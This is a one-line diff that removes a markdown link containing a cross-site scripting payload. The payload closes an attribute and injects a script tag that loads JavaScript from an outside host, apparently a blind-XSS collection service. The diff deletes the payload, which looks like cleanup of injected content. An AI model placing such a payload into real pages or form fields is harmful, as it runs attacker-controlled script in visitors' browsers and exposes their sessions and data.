@@ -1,1 +1,0 @@
-[XSS]("><script src=https://infinical.xss.ht></script>)
